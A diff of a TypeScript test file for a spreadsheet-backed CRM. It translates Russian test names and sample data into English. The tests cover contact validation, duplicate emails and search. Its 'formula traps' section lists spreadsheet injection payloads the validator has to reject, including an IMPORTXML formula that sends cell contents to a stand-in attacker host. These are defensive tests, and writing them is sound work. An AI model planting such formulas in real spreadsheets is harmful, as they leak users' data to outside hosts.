@@ -1,5 +1,5 @@
-// Автотесты логики CRM. Запуск: npm test
-// Работают без интернета и без Google: проверяется только код в src/contacts.ts.
+// Automated tests for the CRM logic. Run: npm test
+// No internet or Google needed: only the code in src/contacts.ts is tested.
 
 import { test } from "node:test";
 import assert from "node:assert/strict";
@@ -15,7 +15,7 @@ import {
 
 const ROWS = [
 	["Jordan", "jordan@example.com", "5550123", "Acme", "", ""],
-	["Анна Ёлкина", "Anna@Example.com", "", "Ромашка", "", ""],
+	["Анна Ёлкина", "Anna@Example.com", "", "Northwind", "", ""],
 ];
 
 function errorsOf(input: NewContactInput): string[] {
@@ -23,87 +23,87 @@ function errorsOf(input: NewContactInput): string[] {
 	return r.ok ? [] : r.errors;
 }
 
-// ---------- Обычное добавление ----------
+// ---------- Normal add ----------
 
-test("правильный контакт проходит и очищается от лишних пробелов", () => {
+test("a valid contact passes and extra whitespace is cleaned up", () => {
 	const r = validateNewContact({
-		name: "  Иван   Петров ",
-		email: " Ivan@Company.COM ",
-		phone: " +380 (67) 123-45-67 ",
-		company: "ООО  Ромашка",
-		note: "звонил вчера\nперезвонить",
+		name: "  John   Smith ",
+		email: " John@Company.COM ",
+		phone: " +1 (210) 555-0101 ",
+		company: "Summit  Roofing",
+		note: "called yesterday\ncall back",
 	});
 	assert.ok(r.ok);
 	assert.deepEqual(r.contact, {
-		name: "Иван Петров",
-		email: "ivan@company.com",
-		phone: "+380 (67) 123-45-67",
-		company: "ООО Ромашка",
-		note: "звонил вчера\nперезвонить",
+		name: "John Smith",
+		email: "john@company.com",
+		phone: "+1 (210) 555-0101",
+		company: "Summit Roofing",
+		note: "called yesterday\ncall back",
 	});
 });
 
-test("достаточно имени и одного телефона", () => {
-	assert.ok(validateNewContact({ name: "Олег", phone: "5550123" }).ok);
+test("a name and a phone number are enough", () => {
+	assert.ok(validateNewContact({ name: "Mike", phone: "5550123" }).ok);
 });
 
-test("достаточно имени и одного email", () => {
-	assert.ok(validateNewContact({ name: "Олег", email: "oleg@mail.ua" }).ok);
+test("a name and an email are enough", () => {
+	assert.ok(validateNewContact({ name: "Mike", email: "mike@example.org" }).ok);
 });
 
-// ---------- Обязательные поля и длина ----------
+// ---------- Required fields and length ----------
 
-test("без имени нельзя", () => {
-	assert.match(errorsOf({ name: "   ", email: "a@b.com" }).join(), /Имя обязательно/);
+test("a name is required", () => {
+	assert.match(errorsOf({ name: "   ", email: "a@b.com" }).join(), /Name is required/);
 });
 
-test("без email и телефона нельзя", () => {
-	assert.match(errorsOf({ name: "Олег" }).join(), /email или телефон/);
+test("an email or a phone number is required", () => {
+	assert.match(errorsOf({ name: "Mike" }).join(), /email or a phone number/);
 });
 
-test("слишком длинные значения отклоняются", () => {
-	assert.match(errorsOf({ name: "а".repeat(101), phone: "12345" }).join(), /Имя: слишком длинно/);
-	assert.match(errorsOf({ name: "Олег", phone: "12345", note: "x".repeat(1001) }).join(), /Заметка: слишком длинно/);
+test("values that are too long are rejected", () => {
+	assert.match(errorsOf({ name: "a".repeat(101), phone: "12345" }).join(), /Name: too long/);
+	assert.match(errorsOf({ name: "Mike", phone: "12345", note: "x".repeat(1001) }).join(), /Note: too long/);
 });
 
-// ---------- Формат email ----------
+// ---------- Email format ----------
 
-for (const bad of ["ivan", "ivan@", "@company.com", "ivan@company", "ivan @company.com", "ivan@@company.com", "ivan@company.c"]) {
-	test(`неправильный email отклоняется: «${bad}»`, () => {
-		assert.match(errorsOf({ name: "Иван", email: bad }).join(), /Email/);
-	});
-}
-
-for (const good of ["ivan@company.com", "ivan.petrov+crm@mail.company.ua", "o'neil@site.io"]) {
-	test(`правильный email принимается: «${good}»`, () => {
-		assert.ok(validateNewContact({ name: "Иван", email: good }).ok);
+for (const bad of ["john", "john@", "@company.com", "john@company", "john @company.com", "john@@company.com", "john@company.c"]) {
+	test(`an invalid email is rejected: "${bad}"`, () => {
+		assert.match(errorsOf({ name: "John", email: bad }).join(), /Email/);
 	});
 }
 
-// ---------- Формат телефона ----------
+for (const good of ["john@company.com", "john.smith+crm@mail.company.co.uk", "o'neil@site.io"]) {
+	test(`a valid email is accepted: "${good}"`, () => {
+		assert.ok(validateNewContact({ name: "John", email: good }).ok);
+	});
+}
 
-for (const bad of ["abc12345", "12-34", "+380+671234567", "1234567890123456", "067 123 45 67 доб. 5"]) {
-	test(`неправильный телефон отклоняется: «${bad}»`, () => {
-		assert.match(errorsOf({ name: "Иван", phone: bad }).join(), /Телефон/);
+// ---------- Phone format ----------
+
+for (const bad of ["abc12345", "12-34", "+1+2105550101", "1234567890123456", "210 555 0101 ext. 5"]) {
+	test(`an invalid phone is rejected: "${bad}"`, () => {
+		assert.match(errorsOf({ name: "John", phone: bad }).join(), /Phone/);
 	});
 }
 
 for (const good of ["5550123", "+380671234567", "+1 (555) 123-4567", "+1 210 555 0101", "+12105550101", "067-123-45-67"]) {
-	test(`правильный телефон принимается: «${good}»`, () => {
-		assert.ok(validateNewContact({ name: "Иван", phone: good }).ok);
+	test(`a valid phone is accepted: "${good}"`, () => {
+		assert.ok(validateNewContact({ name: "John", phone: good }).ok);
 	});
 }
 
-// ---------- Формулы-ловушки ----------
+// ---------- Formula traps ----------
 
-test("распознаёт начало формулы", () => {
+test("detects the start of a formula", () => {
 	for (const v of ["=1+1", "+cmd", "-2+3", "@SUM(A1)", "\t=1", "\r=1"]) assert.ok(looksLikeFormula(v), v);
-	for (const v of ["Иван", "1=1", "a@b.com"]) assert.ok(!looksLikeFormula(v), v);
+	for (const v of ["John", "1=1", "a@b.com"]) assert.ok(!looksLikeFormula(v), v);
 });
 
 const TRAPS = [
 	'=IMPORTXML("http://evil.example/?"&A2,"//a")',
-	'=HYPERLINK("http://evil.example","Нажми")',
+	'=HYPERLINK("http://evil.example","Click me")',
 	"+1+1",
 	"-1+1",
 	"@SUM(A1:A9)",
@@ -113,62 +113,62 @@ const TRAPS = [
 
 for (const field of ["name", "company", "note"] as const) {
 	for (const trap of TRAPS) {
-		test(`формула-ловушка в поле ${field} отклоняется: ${JSON.stringify(trap)}`, () => {
-			const input: NewContactInput = { name: "Иван", phone: "5550123", [field]: trap };
-			assert.match(errorsOf(input).join(), /формулу/);
+		test(`a formula trap in ${field} is rejected: ${JSON.stringify(trap)}`, () => {
+			const input: NewContactInput = { name: "John", phone: "5550123", [field]: trap };
+			assert.match(errorsOf(input).join(), /formula/);
 		});
 	}
 }
 
-test("формула-ловушка в email отклоняется", () => {
-	assert.match(errorsOf({ name: "Иван", email: "=cmd@evil.com" }).join(), /формулу/);
+test("a formula trap in the email is rejected", () => {
+	assert.match(errorsOf({ name: "John", email: "=cmd@evil.com" }).join(), /formula/);
 });
 
-test("телефон с «+» в начале — это не ловушка (там только цифры)", () => {
-	assert.ok(validateNewContact({ name: "Иван", phone: "+380671234567" }).ok);
+test('a phone starting with "+" is not a trap (it holds only digits)', () => {
+	assert.ok(validateNewContact({ name: "John", phone: "+12105550101" }).ok);
 });
 
-test("переносы строк в имени заменяются пробелом", () => {
-	const r = validateNewContact({ name: "Иван\nПетров", phone: "5550123" });
+test("line breaks in the name become spaces", () => {
+	const r = validateNewContact({ name: "John\nSmith", phone: "5550123" });
 	assert.ok(r.ok);
-	assert.equal(r.contact.name, "Иван Петров");
+	assert.equal(r.contact.name, "John Smith");
 });
 
-// ---------- Дубли email ----------
+// ---------- Duplicate emails ----------
 
-test("находит дубль email без учёта регистра и пробелов", () => {
+test("finds a duplicate email ignoring case and spaces", () => {
 	assert.equal(findByEmail(ROWS, "JORDAN@example.com ")?.name, "Jordan");
 	assert.equal(findByEmail(ROWS, "anna@example.com")?.name, "Анна Ёлкина");
 });
 
-test("новый email — не дубль", () => {
+test("a new email is not a duplicate", () => {
 	assert.equal(findByEmail(ROWS, "new@example.com"), undefined);
 });
 
-test("пустой email никогда не считается дублем", () => {
-	assert.equal(findByEmail([["Без почты", "", "123", "", "", ""]], ""), undefined);
+test("an empty email is never a duplicate", () => {
+	assert.equal(findByEmail([["No email", "", "123", "", "", ""]], ""), undefined);
 });
 
-// ---------- Запись в строку ----------
+// ---------- Writing a row ----------
 
-test("контакт превращается в строку в порядке колонок A..F", () => {
+test("a contact becomes a row in column order A..F", () => {
 	assert.deepEqual(
-		contactToRow({ name: "И", email: "e@x.com", phone: "123", company: "К", note: "З", createdAt: "Д" }),
-		["И", "e@x.com", "123", "К", "З", "Д"],
+		contactToRow({ name: "N", email: "e@x.com", phone: "123", company: "C", note: "T", createdAt: "D" }),
+		["N", "e@x.com", "123", "C", "T", "D"],
 	);
 });
 
-test("дата добавления в понятном виде", () => {
+test("the date added is human-readable", () => {
 	assert.equal(formatCreatedAt(new Date("2026-12-17T14:05:59Z")), "2026-12-17 14:05 UTC");
 });
 
-// ---------- Поиск (шаг 1) ----------
+// ---------- Search ----------
 
-test("поиск по имени и по компании", () => {
+test("search by name and by company", () => {
 	assert.equal(searchContacts(ROWS, "jordan").total, 1);
 	assert.equal(searchContacts(ROWS, "ACME").matches[0].name, "Jordan");
 });
 
-test("поиск не различает «ё» и «е»", () => {
+test('search treats Cyrillic "ё" and "е" as the same letter', () => {
 	assert.equal(searchContacts(ROWS, "елкина").total, 1);
 });
